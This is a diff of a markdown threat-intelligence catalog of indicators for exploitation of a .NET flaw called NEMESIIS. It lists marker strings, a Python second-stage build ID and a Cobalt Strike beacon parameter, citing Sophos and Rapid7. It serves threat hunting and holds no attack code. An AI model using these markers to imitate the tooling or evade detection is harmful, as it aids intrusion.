+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): execution marker followed by an identifier and the host name, which Sophos says matches the output of at least one public PoC. Vendor spelling `NEMESIIS-RCE:<8-character identifier>-<hostname>` (character set not given). Type other because it is a marker string. A public PoC's marker: a match means the PoC, not one actor.
+
+### `NEMESIIS<5alnum><digits>`
+
+type: other · ⚠ pattern, not a literal value
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): the section markers `NEMESIIS<5alnum>00` through `NEMESIIS<5alnum>03` (`<digits>` here) in the most common variant, echoed between discovery commands so the tool can parse the output. Vendor spelling `NEMESIIS<5 random characters>00 through NEMESIIS<5 random characters>03`; Figure 1 (image-read) shows the same form. Type other because it is a marker string.
+
+### `NEMESIISEND9F3A`
+
+type: other
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence high; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): fixed completion marker of the `nem_<8hex>.txt` variant. Type other because it is a marker string.
 
 ### `WindowsUpgrade.Upgrade`
 
@@ -1827,6 +2744,24 @@ type: other
 type: other · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium) · ⚠ pattern, not a literal value
 
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: c2; first-hand, confidence high; Rapid7 beacon configuration (sample analysis): `POST Parameter` that carries the session ID in the POST requests of the C-09 beacon. Vendor spelling `<XOR + Base64URL SessionId>`.
+
+### `__NEMESIIS_DONE__`
+
+type: other
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): completion marker of the `nmx_<8hex>.txt` variant. Type other because it is a marker string.
+
+### `aa3e9988-5b7b-4f72-89ee-ae797b369ba1`
+
+type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: marker; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "Build ID" of the Python second stage `e4df7b41…` fetched by `1.ps1`. Type other because it is a build identifier.; ALSO-LINKED: C-02 low — a Python second stage that carries an Ethereum contract and wallet, like the EtherHiding Python backdoor Huntress describes (technique only; Huntress publishes no contract or hash)
+
+### `nemesiis-end`
+
+type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; report text): string each payload command appended to its output file `o` in the temporary folder; Table 1 spells it `NEMESIIS-END`. Type other because it is a marker string.; VARIANT: `NEMESIIS-END` (Sophos, Table 1; the same marker in upper case, our reading)
 
 ### `nmsadm`
 
